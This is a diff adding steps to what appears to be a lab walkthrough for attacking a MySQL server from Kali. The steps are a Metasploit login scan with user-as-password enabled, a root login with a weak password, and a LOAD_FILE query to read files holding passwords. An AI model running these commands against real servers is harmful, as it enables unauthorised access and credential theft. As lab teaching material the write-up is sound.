@@ -21,3 +21,17 @@ The settings you're going to want to change are RHOSTS, to do so simply type:
 ```
 set RHOSTS [ip of target]
 ``` 
+Change USER_AS_PASS to "true" 
+```
+set user_as_pass true
+```
+Now simply type _exploit_ and it should exploit this target
+---
+Open a new terminal in kali and log in to the sql server:
+```
+mysql -u root -ppassword -h ip-target1
+```
+To view passwords accessible from root use 
+```
+SELECT LOAD_FILE('/filefolder/name');
+```
